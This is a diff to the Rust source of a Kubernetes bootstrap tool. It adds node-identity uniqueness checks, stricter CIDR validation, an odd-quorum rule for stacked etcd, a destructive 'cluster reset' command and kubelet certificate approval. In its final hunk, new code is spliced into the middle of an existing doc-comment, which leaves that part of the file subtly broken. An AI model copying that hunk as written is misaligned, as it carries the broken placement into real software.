@@ -420,6 +420,167 @@ fn check_distinct_node_addresses(nodes: &[(&str, &str)]) -> Result<()> {
     ))
 }
 
+/// What Kubernetes uses to tell one node from another.
+///
+/// «Unique hostname, MAC address, and product_uuid for every node» is the
+/// FIRST of the documented node prerequisites, and the one this engine never
+/// checked: «Kubernetes uses these values to uniquely identify the nodes in
+/// the cluster. If these values are not unique to each node, the installation
+/// process may fail.»
+///
+/// A node cannot answer this by itself — uniqueness is a property of the SET —
+/// which is why the node preflight prints these values and refuses nothing,
+/// and the comparison lives here, where every host is in view.
+#[derive(Debug, Clone, PartialEq, Eq, Default)]
+pub(crate) struct NodeIdentity {
+    pub hostname: String,
+    /// Only interfaces with a backing device. See [`NODE_IDENTITY_COMMAND`].
+    pub macs: Vec<String>,
+    /// Empty when the node could not be measured — NOT a duplicate. See
+    /// [`check_distinct_node_identities`].
+    pub product_uuid: String,
+}
+
+/// The one command that reads an identity, run as root on the node.
+///
+/// **`/sys/class/net/*/device` is the filter, and it is the whole reason this
+/// is not just `ip link`.** A node has interfaces whose MAC says nothing about
+/// identity: `lo` is all zeros, a bridge or a dummy is all zeros or random,
+/// and a veth pair is random per boot. Comparing those across hosts would
+/// report two nodes as duplicates because both have `lo`, and report two
+/// clones as distinct because their veths differ. An interface with a backing
+/// device — physical, or a virtio NIC in a VM, both of which have the symlink —
+/// is the one whose address is an identity.
+///
+/// `product_uuid` is mode 0400 root-only (measured 2026-12-05), so this reads
+/// as root like the rest of the bootstrap; a failure to read leaves the line
+/// empty rather than aborting, because an unmeasurable node is not a duplicate
+/// one.
+const NODE_IDENTITY_COMMAND: &str = "echo \"hostname=$(hostname 2>/dev/null)\"; \
+     for i in /sys/class/net/*; do [ -e \"$i/device\" ] && \
+     echo \"mac=$(cat \"$i/address\" 2>/dev/null)\"; done; \
+     echo \"product_uuid=$(cat /sys/class/dmi/id/product_uuid 2>/dev/null)\"; \
+     exit 0";
+
+/// Parses [`NODE_IDENTITY_COMMAND`]'s output. Pure, so the shapes that matter —
+/// a missing uuid, no physical interface at all, extra output from a login
+/// shell's banner — are a unit test and not a live experiment.
+pub(crate) fn parse_node_identity(text: &str) -> NodeIdentity {
+    let mut id = NodeIdentity::default();
+    for line in text.lines() {
+        let line = line.trim();
+        if let Some(v) = line.strip_prefix("hostname=") {
+            id.hostname = v.trim().to_string();
+        } else if let Some(v) = line.strip_prefix("mac=") {
+            let v = v.trim();
+            // All-zero addresses are what an interface without a real one
+            // reports, and two nodes both reporting them are not two nodes
+            // sharing an identity.
+            if !v.is_empty() && v.chars().any(|c| c != '0' && c != ':') {
+                id.macs.push(v.to_ascii_lowercase());
+            }
+        } else if let Some(v) = line.strip_prefix("product_uuid=") {
+            id.product_uuid = v.trim().to_string();
+        }
+    }
+    id
+}
+
+fn read_node_identity(target: &SshTarget) -> NodeIdentity {
+    // Best-effort: a host that cannot answer gives an empty identity, which
+    // `check_distinct_node_identities` treats as unmeasured rather than as a
+    // match. Every other failure of this host has already been reported by the
+    // recipes and the preflight that ran before it.
+    remote::ssh_run(target, NODE_IDENTITY_COMMAND)
+        .map(|out| parse_node_identity(&out))
+        .unwrap_or_default()
+}
+
+/// Refuses a set of nodes that Kubernetes could not tell apart.
+///
+/// Returns the warnings for what could NOT be measured — a `product_uuid` the
+/// node would not give up, a node with no interface carrying a backing device.
+/// They are warnings and not failures on purpose: «I could not measure this»
+/// and «these two are the same» are different statements, and reporting the
+/// first as the second would refuse working clusters. Saying nothing at all,
+/// though, is how a check comes to be trusted for a guarantee it never gave.
+pub(crate) fn check_distinct_node_identities(
+    nodes: &[(String, NodeIdentity)],
+) -> (Vec<String>, Result<()>) {
+    let mut unmeasured: Vec<String> = Vec::new();
+    // (what, value -> labels). One pass per dimension, so the message names
+    // WHICH of the three collided: they have different causes and different
+    // remedies.
+    let mut collisions: Vec<String> = Vec::new();
+
+    let mut note = |what: &str, pairs: Vec<(&str, String)>| {
+        let mut groups: Vec<(String, Vec<&str>)> = Vec::new();
+        for (label, value) in pairs {
+            match groups.iter_mut().find(|(v, _)| *v == value) {
+                Some((_, labels)) => labels.push(label),
+                None => groups.push((value, vec![label])),
+            }
+        }
+        for (value, labels) in groups.iter().filter(|(_, l)| l.len() > 1) {
+            collisions.push(format!("{what} {value} shared by {}", labels.join(", ")));
+        }
+    };
+
+    note(
+        "hostname",
+        nodes
+            .iter()
+            .filter(|(_, id)| !id.hostname.is_empty())
+            .map(|(label, id)| (label.as_str(), id.hostname.clone()))
+            .collect(),
+    );
+    note(
+        "product_uuid",
+        nodes
+            .iter()
+            .filter(|(_, id)| !id.product_uuid.is_empty())
+            .map(|(label, id)| (label.as_str(), id.product_uuid.clone()))
+            .collect(),
+    );
+    note(
+        "MAC",
+        nodes
+            .iter()
+            .flat_map(|(label, id)| id.macs.iter().map(move |m| (label.as_str(), m.clone())))
+            .collect(),
+    );
+
+    for (label, id) in nodes {
+        if id.hostname.is_empty() {
+            unmeasured.push(format!("{label}: hostname"));
+        }
+        if id.product_uuid.is_empty() {
+            unmeasured.push(format!("{label}: product_uuid"));
+        }
+        if id.macs.is_empty() {
+            unmeasured.push(format!("{label}: MAC of a physical interface"));
+        }
+    }
+
+    if collisions.is_empty() {
+        return (unmeasured, Ok(()));
+    }
+    (
+        unmeasured,
+        Err(Error::coded(
+            6705,
+            Error::Unavailable(super::po::tf(
+                "these nodes cannot be told apart: {groups}. Kubernetes identifies a node by its \
+                 hostname, its MAC address and its product_uuid, and two nodes sharing one write \
+                 to the SAME Node object — the cluster then reports fewer nodes than were built, \
+                 with nothing saying why. Nothing was bootstrapped. `delonix explain DX-6705` has \
+                 the cause and the fix for each of the three",
+                &[("groups", &collisions.join("; "))],
+            )),
+        )),
+    )
+}
+
 /// The node count this spec resolves to — hosts in `mode: ssh` (the bootstrap
 /// path always has them populated by now), replicas otherwise. The engine's
 /// `default` -> Cilium selection keys on it, so it is computed once here.
@@ -609,13 +770,29 @@ pub(crate) fn valid_endpoint(s: &str) -> bool {
             .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '-' | ':'))
 }
 
-/// Simple CIDR (`10.244.0.0/16`) — only digits/`.`/`/`. Same security
-/// rationale as [`valid_endpoint`] (used in `kubeadm init`'s `--pod-network-cidr`/
-/// `--service-cidr`).
+/// A real IPv4 CIDR (`10.244.0.0/16`), parsed.
+///
+/// **It used to be a CHARACTER-SET check** — digits, `.` and `/` and nothing
+/// else — for a sound reason that it did satisfy: the value is interpolated
+/// into a remote `bash -c`, so the charset is a shell-injection defence (same
+/// rationale as [`valid_endpoint`]). The trouble was the promise. `"1"`,
+/// `"1.2.3.4"`, `"....///"` and `"10.244.0.0/99"` all passed, and the error
+/// message said «CIDR format expected» — so the real failure arrived later,
+/// from `kubeadm` on a host, after machines existed.
+///
+/// `net_profiles::Cidr4::parse` is the parser this should always have called:
+/// it keeps the charset defence (strict `u8` octets, no shorthand, no leading
+/// zeros) and adds the meaning — four octets, a prefix of 0..=32. It was
+/// written for the overlap arithmetic, and its own doc-comment already named
+/// THIS function as the weak one; wiring them together is the whole fix.
+///
+/// Host bits are accepted, not refused: `Cidr4::parse` masks them off and
+/// `kubeadm` does the same, so refusing `10.244.0.1/16` would be stricter than
+/// the tool this value is for. IPv6 stays rejected, as it already was — the
+/// charset never allowed `:` — and that is a real limit of this engine's
+/// cluster CIDRs rather than something this change introduces.
 fn valid_cidr(s: &str) -> bool {
-    !s.is_empty()
-        && s.chars()
-            .all(|c| c.is_ascii_digit() || matches!(c, '.' | '/'))
+    super::net_profiles::Cidr4::parse(s).is_some()
 }
 
 /// Kubernetes version (`1.31` or `1.31.2`) — only digits/`.`. Same
@@ -719,6 +896,36 @@ fn validate(spec: &ClusterSpec) -> Result<()> {
             )
             .into(),
         ));
+    }
+    // Stacked etcd is the DEFAULT, and with it every control plane IS an etcd
+    // member — so `controlPlane.replicas: 2` builds a two-member etcd cluster:
+    // quorum 2, fault tolerance ZERO. Losing either node freezes the API,
+    // which makes it strictly worse than the single node it was meant to
+    // improve on.
+    //
+    // The rule is not new: the `external` arm below already refuses an even
+    // `etcd.hosts` above one, for exactly this reason. It was simply never
+    // applied to the case that is the default, where the etcd members are not
+    // written down as hosts but implied by the control-plane count.
+    if spec.etcd.mode == "stacked"
+        && spec.control_plane.count() > 1
+        && spec.control_plane.count().is_multiple_of(2)
+    {
+        let n = spec.control_plane.count();
+        return Err(Error::Invalid(super::po::tf(
+            "spec.controlPlane has {n} nodes with the default stacked etcd — every control-plane IS an \
+             etcd member, so {n} members give quorum {q} and tolerate {f} failure(s): exactly as many as \
+             {m} would, so the extra machine buys no availability and raises the count that has to stay \
+             up. With 2 it is worse than 1, because quorum 2 means BOTH must be up. Kubernetes asks for \
+             an ODD number, «a minimum of three stacked control plane nodes for an HA cluster» — use 1 \
+             (dev/test, no HA), 3, 5, ...",
+            &[
+                ("n", &n.to_string()),
+                ("q", &(n / 2 + 1).to_string()),
+                ("f", &(n / 2 - 1).to_string()),
+                ("m", &(n - 1).to_string()),
+            ],
+        )));
     }
     if let Some(ep) = &spec.control_plane_endpoint {
         if !valid_endpoint(ep) {
@@ -1474,6 +1681,28 @@ pub enum ClusterCmd {
         #[arg(long)]
         no_drain: bool,
     },
+    /// Tear a `mode: ssh` cluster back down so `cluster apply` can run again.
+    ///
+    /// Runs the teardown Kubernetes documents — `kubeadm reset -f`, plus the
+    /// iptables/IPVS flush, `/etc/cni/net.d` and `~/.kube` that reset
+    /// explicitly leaves behind — on every host of the manifest: workers
+    /// first, control-plane leader last, so a stacked etcd quorum is not taken
+    /// down under the members still to be reset.
+    ///
+    /// DESTROYS every workload and all etcd data on those hosts. It exists
+    /// because an interrupted bootstrap leaves a host that the next `kubeadm
+    /// init` refuses, and until now `mode: ssh` had no way out of that state
+    /// (`cluster destroy` removes VMs, which these hosts are not).
+    Reset {
+        /// Manifest with the `kind: KubernetesCluster` document (default: `./delonix-manifest.yaml`).
+        #[arg(short = 'f', long, value_hint = clap::ValueHint::FilePath)]
+        file: Option<PathBuf>,
+        /// Reset only this host instead of the whole cluster.
+        node: Option<String>,
+        /// Skip the confirmation prompt (REQUIRED when stdin is not a terminal).
+        #[arg(long)]
+        force: bool,
+    },
     /// Back up etcd's keyspace to a local file (VM-provisioned clusters only).
     ///
     /// `etcd.mode: stacked` (the kubeadm default) only — `etcd.mode:
@@ -1857,6 +2086,7 @@ pub fn run(action: ClusterCmd) -> Result<()> {
             node,
             no_drain,
         } => cmd_upgrade(file, &to, node.as_deref(), no_drain),
+        ClusterCmd::Reset { file, node, force } => cmd_reset(file, node.as_deref(), force),
         ClusterCmd::Backup { name, to } => super::etcd_backup::backup(&name, to),
         ClusterCmd::Restore { name, from } => super::etcd_backup::restore(&name, &from),
     }
@@ -2270,13 +2500,41 @@ fn find_upgrade_target<'a>(spec: &'a ClusterSpec, label: &str) -> Result<&'a Hos
         })
 }
 
-/// Bumps `pkg`(s) to `version` via the SAME `pkgs.k8s.io` repository
-/// `k8s_recipes::k8s_host_recipes` already configured on this host, and
-/// re-holds them afterward. The `=<version>-*` apt version glob sidesteps
-/// needing the exact Debian revision suffix (`1.32.1-1.1`) that only the
-/// repository itself knows — `apt-get install pkg=1.32.1` alone would 404 on
-/// the FULL package version string, not the Kubernetes version.
+/// Bumps `pkg`(s) to `version`, moving the host's `pkgs.k8s.io` repository to
+/// that version's MINOR first, and re-holds them afterward.
+///
+/// The `=<version>-*` apt version glob sidesteps needing the exact Debian
+/// revision suffix (`1.32.1-1.1`) that only the repository itself knows —
+/// `apt-get install pkg=1.32.1` alone would 404 on the FULL package version
+/// string, not the Kubernetes version.
+///
+/// **BUG FOUND (2026-12-05): no minor upgrade could ever have worked.** This
+/// function's own doc-comment used to promise it used «the SAME `pkgs.k8s.io`
+/// repository `k8s_recipes::k8s_host_recipes` already configured on this
+/// host», and that was precisely the defect. `pkgs.k8s.io` publishes a
+/// SEPARATE repository per minor, and Kubernetes documents editing
+/// `/etc/apt/sources.list.d/kubernetes.list` as a required step of any minor
+/// upgrade («Change the version in the URL to the next available minor
+/// release»). Keeping the old repo meant `delonix cluster upgrade --to
+/// 1.38.0` on a 1.37 host ran `apt-get install kubeadm=1.38.0-*` against an
+/// index that has no 1.38 package at all, and failed on every node. Only
+/// PATCH upgrades inside one minor ever worked, and nothing said so.
+///
+/// The repository step is [`k8s_recipes::k8s_repo_recipe`] — the same recipe
+/// `prepare_host` runs — and not an `echo 'deb …'` written here, because two
+/// places that configure one repository drift. Its check is version-aware, so
+/// a patch upgrade inside the same minor still touches nothing.
 fn bump_k8s_packages(target: &SshTarget, label: &str, version: &str, pkgs: &[&str]) -> Result<()> {
+    let repo = k8s_recipes::k8s_repo_recipe(version);
+    if !remote::ssh_check(target, &repo.check) {
+        output::info(&super::po::tf(
+            "[{label}] moving the Kubernetes apt repository to v{mm} (a minor upgrade needs it; \
+             the packages for {mm} are not in the old minor's index)",
+            &[("label", label), ("mm", k8s_recipes::major_minor(version))],
+        ));
+        remote::ssh_run(target, &repo.apply)
+            .map_err(|e| Error::Invalid(format!("[{label}] {}: {e}", repo.name)))?;
+    }
     let pkg_specs: Vec<String> = pkgs.iter().map(|p| format!("{p}={version}-*")).collect();
     let unhold = pkgs.join(" ");
     let cmd = format!(
@@ -2380,6 +2638,191 @@ fn upgrade_one_node(
             ],
         )
     );
+    Ok(())
+}
+
+/// The per-host teardown Kubernetes documents, as ONE string, so the order is
+/// visible and the same on every host.
+///
+/// `kubeadm reset` is best-effort and explicitly leaves four things behind.
+/// The docs name each and give the command: it «does not reset or clean up
+/// iptables rules or IPVS tables», it does not clean `/etc/cni/net.d`, it does
+/// not clean `$HOME/.kube`, and `/etc/kubernetes/tmp` needs
+/// `--cleanup-tmp-dir`. A teardown that ran only `kubeadm reset` would leave a
+/// node that fails the NEXT `kubeadm init` at preflight, which is the same
+/// class of half-done state this command exists to clear.
+///
+/// **What it deliberately does not claim.** `iptables -F` reaches nftables on
+/// these images (Ubuntu 24.04 ships iptables-nft), but a CNI whose dataplane
+/// is eBPF — Cilium — keeps its state in maps no `iptables` flush touches, and
+/// `ip link delete` of its devices is not attempted here. The report says so
+/// rather than implying the node is pristine; `cluster reset` on a Cilium node
+/// is followed by a reboot if the next thing is a different pod network.
+///
+/// `|| true` on everything after the reset, and ONLY there: a missing
+/// `ipvsadm` (not installed unless `kubeProxy: ipvs` was chosen) or an absent
+/// `/etc/cni/net.d` must not make a teardown report failure, while
+/// `kubeadm reset` itself failing IS the signal that this host did not come
+/// clean.
+fn reset_host_command() -> String {
+    // The things `kubeadm reset` documents that it leaves behind, in the docs'
+    // own order. Each tolerates absence: `ipvsadm` is not installed unless
+    // `kubeProxy: ipvs` was chosen, and `/etc/cni/net.d` is missing on a host
+    // whose CNI never got as far as being written.
+    let cleanup = [
+        "iptables -F",
+        "iptables -t nat -F",
+        "iptables -t mangle -F",
+        "iptables -X",
+        "ipvsadm -C 2>/dev/null",
+        "rm -rf /etc/cni/net.d",
+        "rm -rf $HOME/.kube",
+    ]
+    .map(|c| format!("{c} || true"))
+    .join("; ");
+    // `rc=$?` … `exit $rc`, and NOT one `&&`/`|| true` chain.
+    //
+    // This shape is the fix for a defect the first version of this function
+    // shipped with: `kubeadm reset && iptables -F || true && …` ends in
+    // `|| true`, and `&&`/`||` are equal-precedence and left-associative in
+    // POSIX sh, so the chain's exit status was the LAST clause's — 0 — even
+    // when `kubeadm reset` had failed. `ssh_run` would have returned `Ok`, the
+    // host would have been reported clean, and the next `kubeadm init` would
+    // have failed at preflight with no explanation on the operator's screen:
+    // precisely the silence this phase exists to remove. Capturing `$?` before
+    // the cleanups and exiting with it keeps both properties at once — every
+    // cleanup still runs, and the reset's verdict is still the command's.
+    format!("kubeadm reset -f --cleanup-tmp-dir; rc=$?; {cleanup}; exit $rc")
+}
+
+/// The order a teardown has to follow: workers, then the non-leader control
+/// planes, then the leader LAST.
+///
+/// `kubeadm reset` on a host running a STACKED etcd member also removes that
+/// member. Resetting the leader first would therefore take the quorum down
+/// while members that have not been reset yet still depend on it, and THEIR
+/// resets would then block trying to deregister from a cluster that no longer
+/// answers. The leader is `control_plane.hosts[0]` — the same host
+/// `kubeadm_init` runs `kubeadm init` on, so "leader" means the same thing in
+/// both directions of the lifecycle.
+///
+/// Pure, and separate from [`cmd_reset`], so the order can be asserted without
+/// a manifest, an ssh server or a cluster.
+fn reset_order(spec: &ClusterSpec) -> Vec<&HostSpec> {
+    spec.workers
+        .hosts
+        .iter()
+        .chain(spec.control_plane.hosts.iter().skip(1))
+        .chain(spec.control_plane.hosts.first())
+        .collect()
+}
+
+/// `delonix cluster reset` — the teardown that `mode: ssh` never had.
+///
+/// **Why it exists.** `kubeadm_init`'s [`ControlPlaneState::Dirty`] names a
+/// state the operator then had no command for: `cluster destroy` only handles
+/// VM-provisioned clusters (`destroy_vm_cluster`), so a `mode: ssh` cluster
+/// whose bootstrap died partway could only be recovered by hand, on every
+/// host, from the Kubernetes documentation. For a tool whose first
+/// doc-comment promises «idempotent … Idempotency WITHOUT a state file», that
+/// was the widest gap in the promise.
+///
+/// **The order is the etcd quorum's, not the manifest's.** Workers first, then
+/// the non-leader control planes, then the leader. `kubeadm reset` on a
+/// STACKED control-plane host also removes that host's own etcd member, so
+/// resetting the leader first would take the quorum down under the members
+/// that have not been reset yet, and their own resets would then hang trying
+/// to reach a cluster that no longer answers. Every host is attempted even
+/// when one fails — the same choice `apply_ssh`'s parallel host prep makes,
+/// and for the same reason: an operator tearing a cluster down wants the list
+/// of hosts that did not come clean, not the first one.
+fn cmd_reset(file: Option<PathBuf>, node: Option<&str>, force: bool) -> Result<()> {
+    let path = manifest::resolve_path(file)?;
+    let docs = manifest::load(&path)?;
+    let (doc, spec) = single_cluster_doc(&docs)?;
+    let name = &doc.metadata.name;
+    check_cluster_name(name)?;
+    if spec.mode != "ssh" {
+        return Err(Error::Invalid(super::po::tf(
+            "cluster '{name}': `cluster reset` only applies to `mode: ssh` (hosts this engine \
+             does not own) — a `mode: vm` cluster is torn down with `delonix cluster destroy \
+             {name}`, which removes the VMs themselves, and a `mode: kind` one the same way",
+            &[("name", name)],
+        )));
+    }
+    let ordered = reset_order(&spec);
+    let targets: Vec<&HostSpec> = match node {
+        Some(n) => {
+            let h = ordered
+                .iter()
+                .copied()
+                .find(|h| h.label() == n)
+                .ok_or_else(|| {
+                    let names: Vec<String> = ordered.iter().map(|h| h.label()).collect();
+                    Error::Invalid(super::po::tf(
+                        "no host named '{label}' in the manifest — available: {names}",
+                        &[("label", n), ("names", &names.join(", "))],
+                    ))
+                })?;
+            vec![h]
+        }
+        None => ordered,
+    };
+    let labels: Vec<String> = targets.iter().map(|h| h.label()).collect();
+    if !super::prune::confirm(
+        force,
+        &super::po::tf(
+            "`cluster reset` tears down cluster '{name}' on {n} host(s) — pass --force to \
+             confirm when not on a terminal",
+            &[("name", name), ("n", &targets.len().to_string())],
+        ),
+        Some(super::po::tf(
+            "This runs `kubeadm reset -f` on {hosts} (workers first, control-plane leader \
+             last, so the etcd quorum is not taken down under the members still to be \
+             reset), then flushes iptables/IPVS and removes /etc/cni/net.d and ~/.kube on \
+             each. EVERY Kubernetes workload and all etcd data on those hosts is destroyed. \
+             A CNI with an eBPF dataplane (Cilium) keeps state no iptables flush reaches — \
+             reboot those hosts before bringing a different pod network up.",
+            &[("hosts", &labels.join(", "))],
+        )),
+        super::po::t("Continue? [y/N]"),
+    )? {
+        return Ok(());
+    }
+    let cmd = reset_host_command();
+    let mut p = output::Progress::new();
+    let mut errors: Vec<String> = Vec::new();
+    for h in &targets {
+        let label = h.label();
+        p.step(
+            &format!("{} '{label}'", super::po::t("Resetting host")),
+            "🧹",
+        );
+        match remote::ssh_run(&target_for(h, &spec.ssh), &cmd) {
+            Ok(_) => p.ok(),
+            Err(e) => {
+                // `fail`, not `ok`: a host that was never reached must not be
+                // reported with a green tick on a command that destroys data.
+                p.fail();
+                errors.push(format!("[{label}] kubeadm reset: {e}"));
+            }
+        }
+    }
+    // The local side: the cached kubeconfig and the ~/.kube/config entries this
+    // cluster was merged into. Left behind, they make `cluster kubectl` talk to
+    // an endpoint that no longer has a cluster — the same reason
+    // `destroy_vm_cluster` removes them.
+    let dest = state_root().join("clusters");
+    let _ = remove_ssh_kubeconfig_entries(&dest, name);
+    combine_host_prep_errors(errors)?;
+    output::info(&super::po::tf(
+        "cluster '{name}': {n} host(s) reset — `delonix cluster apply -f {path}` can run again",
+        &[
+            ("name", name),
+            ("n", &targets.len().to_string()),
+            ("path", &path.display().to_string()),
+        ],
+    ));
     Ok(())
 }
 
@@ -2730,11 +3173,16 @@ fn apply_ssh(
     // passing in silence.
     let preflight_script = vmimage::workspace_dist_file("delonix-node-preflight.sh").ok();
 
-    let all_hosts: Vec<&HostSpec> = spec
+    // Paired with the role, which the node preflight needs for its port
+    // checks. Built from the two lists rather than from a predicate on the
+    // host, so «which of these is a control plane» has exactly one answer and
+    // it is the manifest's.
+    let all_hosts: Vec<(&HostSpec, &'static str)> = spec
         .control_plane
         .hosts
         .iter()
-        .chain(spec.workers.hosts.iter())
+        .map(|h| (h, ROLE_CONTROL_PLANE))
+        .chain(spec.workers.hosts.iter().map(|h| (h, ROLE_WORKER)))
         .collect();
 
     // Same `Progress` convention as `provision_and_apply` above (and
@@ -2773,10 +3221,10 @@ fn apply_ssh(
     // every host is now prepared regardless of the others' outcome and ALL
     // failures are reported together — strictly more useful for an operator
     // fixing a multi-host manifest than discovering one broken host per run.
-    let errors: Vec<String> = std::thread::scope(|scope| {
+    let (errors, identities) = std::thread::scope(|scope| {
         let handles: Vec<_> = all_hosts
             .iter()
-            .map(|h| {
+            .map(|(h, role)| {
                 let target = target_for(h, &spec.ssh);
                 let label = h.label();
                 let prep = HostPrep {
@@ -2786,20 +3234,43 @@ fn apply_ssh(
                     cli_bin: &cli_bin,
                     profile: &spec.cni,
                     preflight_script: preflight_script.as_deref(),
+                    role,
                 };
-                scope.spawn(move || prepare_host(&target, &label, &prep))
+                scope.spawn(move || {
+                    let outcome = prepare_host(&target, &label, &prep);
+                    (label, outcome)
+                })
             })
             .collect();
-        handles
-            .into_iter()
-            .filter_map(|h| match h.join() {
-                Ok(Ok(())) => None,
-                Ok(Err(e)) => Some(e.to_string()),
-                Err(_) => Some(super::po::t("host prep thread panicked").to_string()),
-            })
-            .collect()
+        let mut errors: Vec<String> = Vec::new();
+        let mut identities: Vec<(String, NodeIdentity)> = Vec::new();
+        for h in handles {
+            match h.join() {
+                Ok((label, Ok(id))) => identities.push((label, id)),
+                Ok((_, Err(e))) => errors.push(e.to_string()),
+                Err(_) => errors.push(super::po::t("host prep thread panicked").to_string()),
+            }
+        }
+        (errors, identities)
     });
     combine_host_prep_errors(errors)?;
+    // AFTER every host is prepared and BEFORE `kubeadm init`: uniqueness is a
+    // property of the set, so no single node's preflight can answer it, and
+    // refusing here means nothing was bootstrapped onto machines Kubernetes
+    // cannot tell apart.
+    let (unmeasured, distinct) = check_distinct_node_identities(&identities);
+    if !unmeasured.is_empty() {
+        // Said out loud, because the alternative is a check that is trusted
+        // for a guarantee it did not give. «I could not measure this» is not
+        // «these are distinct».
+        output::warn(&super::po::tf(
+            "node identity not fully verified: {what}. Kubernetes requires a unique hostname, MAC and \
+             product_uuid per node; what could be read was compared and did not collide, and what is \
+             listed here was not read at all",
+            &[("what", &unmeasured.join("; "))],
+        ));
+    }
+    distinct?;
     p.ok();
 
     // Dedicated etcd cluster (`etcd.mode: external`) — bootstrapped BEFORE
@@ -2834,6 +3305,60 @@ fn apply_ssh(
         .control_plane_endpoint
         .clone()
         .unwrap_or_else(|| cp1.ip.clone());
+
+    // BEFORE `kubeadm init`, and before any control-plane join, because the
+    // `--config` rendered below NAMES these three files in
+    // `apiServer.extraArgs` — and a flag naming a file that is not there is
+    // not a degraded API server, it is one that exits at startup and keeps
+    // exiting. `kubeadm init` would then sit at `wait-control-plane` until it
+    // timed out, which is exactly the half-built state B9 exists to detect
+    // and would now have to clean up.
+    //
+    // On EVERY control-plane host, not just the leader: a host that joins with
+    // `kubeadm join --control-plane` builds its own API server static pod from
+    // the ClusterConfiguration stored in the cluster, extraArgs and all, so
+    // the second control plane needs the same three files as the first and
+    // nobody passes them to it.
+    //
+    // Workers get nothing from this: they run no API server.
+    p.step(
+        super::po::t("Installing the control-plane security files"),
+        "🔐",
+    );
+    let security_files = control_plane_security_files(&cp1_target)?;
+    for h in &spec.control_plane.hosts {
+        install_control_plane_security_files(
+            &target_for(h, &spec.ssh),
+            &h.label(),
+            &security_files,
+        )?;
+    }
+    // An existing control plane's static pod manifest was generated before
+    // these flags existed, so the files just installed are INERT there until
+    // the manifests are regenerated. Saying so is the whole reason this check
+    // exists: the alternative is a step that reports a hardening which did
+    // not happen, which is the defect this audit has now found three times.
+    if apiserver_reads_the_security_files(&cp1_target) == Some(false) {
+        output::warn(&super::po::tf(
+            "[{host}] the control plane is already running and its kube-apiserver manifest does not read these files yet — they are installed but NOT in force: Secrets stay in plaintext, every namespace stays `privileged`, and nothing is audited. Regenerating the control-plane manifests is what applies them (`kubeadm upgrade apply` on the leader, i.e. `delonix cluster upgrade`); a cluster created by this apply gets them from the start",
+            &[("host", &cp1.label())],
+        ));
+    }
+    output::info(&if security_files.encryption_key_reused {
+        super::po::tf(
+            "Secret encryption: reusing the key already on {host} ({n} control-plane(s))",
+            &[
+                ("host", &cp1.label()),
+                ("n", &spec.control_plane.hosts.len().to_string()),
+            ],
+        )
+    } else {
+        super::po::tf(
+            "Secret encryption: a new secretbox key, installed on {n} control-plane(s)",
+            &[("n", &spec.control_plane.hosts.len().to_string())],
+        )
+    });
+    p.ok();
 
     p.step(
         super::po::t("Bootstrapping control-plane (kubeadm init)"),
@@ -2971,6 +3496,20 @@ fn apply_ssh(
                 ("nt", &r.nodes_total.to_string()),
             ],
         ));
+        // The distinction the readiness predicate stopped letting decide the
+        // verdict is SAID instead. A cordoned node has a working pod network
+        // — that is why it counts above — but the operator still has to know
+        // that nothing new will schedule onto it until it is uncordoned, and
+        // a bootstrap that found one is usually a re-`apply` over a cluster
+        // whose `upgrade` did not finish.
+        if r.nodes_cordoned > 0 {
+            output::warn(&super::po::tf(
+                "{n} of those node(s) are cordoned (Ready,SchedulingDisabled) — their pod \
+                 network is up, but nothing new will schedule there until you uncordon them: \
+                 `delonix cluster {name} kubectl uncordon <node>`",
+                &[("n", &r.nodes_cordoned.to_string()), ("name", name)],
+            ));
+        }
         Some(true)
     } else if waits_for_ready(spec, wait_ready) {
         p.step(super::po::t("Waiting for all nodes to be Ready"), "⏳");
@@ -2980,6 +3519,42 @@ fn apply_ssh(
     } else {
         None
     };
+
+    // `serverTLSBootstrap: true` in the rendered `KubeletConfiguration` made
+    // every kubelet ask for a serving certificate instead of self-signing one.
+    // Nobody approves those by default, and the kubelet does not fall back, so
+    // this is where the other half happens.
+    //
+    // AFTER the readiness block on purpose: a kubelet files its serving CSR
+    // when it registers, so the CSRs exist once the nodes do. On the
+    // `wait_ready: false` path the nodes may not have registered yet and there
+    // is simply nothing to approve — said in the warning below rather than
+    // papered over, because the operator then has to come back to it.
+    let registered = registered_node_names(&cp1_target);
+    match approve_kubelet_serving_csrs(&cp1_target, &registered) {
+        Ok(0) => {
+            // Zero is normal on a re-`apply` (already approved) and abnormal
+            // on a first one, and this engine cannot tell the two apart
+            // without state it does not keep. Said once, quietly, naming where
+            // to look.
+            output::info(super::po::t(
+                "no pending kubelet serving certificate requests to approve (already approved, \
+                 or the nodes have not registered yet — `kubectl get csr`)",
+            ));
+        }
+        Ok(n) => output::info(&super::po::tf(
+            "approved {n} kubelet serving certificate request(s)",
+            &[("n", &n.to_string())],
+        )),
+        Err(e) => output::warn(&super::po::tf(
+            "could not approve the kubelet serving certificate requests: {e}. Those kubelets \
+             asked the cluster for a serving certificate (serverTLSBootstrap) and do NOT fall \
+             back to a self-signed one, so `kubectl logs` and `kubectl exec` against them will \
+             fail until the requests are approved: `delonix cluster {name} kubectl get csr`, \
+             then `... certificate approve <name>`",
+            &[("e", &e.to_string()), ("name", name)],
+        )),
+    }
 
     // The line this replaces said "ready" unconditionally — even on the
     // historical `wait_ready: false` path, where readiness is never even
@@ -3021,6 +3596,137 @@ fn apply_ssh(
 /// Returns `Ok(true)` when every node converged, `Ok(false)` when SOME did
 /// (a legitimate "still converging" case — slow image pulls, a CNI
 /// DaemonSet not yet scheduled — not a reason to fail a bootstrap that
+/// The node names the CLUSTER has registered — the authority on which nodes
+/// exist, as opposed to the manifest, which says which were asked for.
+///
+/// Empty on any failure, and that is the safe direction: an empty node list
+/// approves nothing. A CSR approved because this call silently returned
+/// something wrong would be the one mistake here with a security cost.
+fn registered_node_names(cp1: &SshTarget) -> Vec<String> {
+    remote::ssh_run(
+        cp1,
+        "kubectl --kubeconfig=/etc/kubernetes/admin.conf get nodes \
+         -o jsonpath='{range .items[*]}{.metadata.name}{\"\\n\"}{end}' 2>/dev/null",
+    )
+    .map(|out| {
+        out.lines()
+            .map(str::trim)
+            .filter(|l| !l.is_empty())
+            .map(str::to_string)
+            .collect()
+    })
+    .unwrap_or_default()
+}
+
+/// The signer whose CSRs this engine will approve, and ONLY this one.
+const KUBELET_SERVING_SIGNER: &str = "kubernetes.io/kubelet-serving";
+
+/// One line per CSR, tab-separated, from the `kubectl` call in
+/// [`approve_kubelet_serving_csrs`]. A named constant because the parser below
+/// and the command that produces its input have to agree on the column order,
+/// and they are forty lines apart.
+const CSR_COLUMNS: &str = "{.metadata.name}{\"\\t\"}{.spec.signerName}{\"\\t\"}\
+                           {.spec.username}{\"\\t\"}{.status.conditions[*].type}";
+
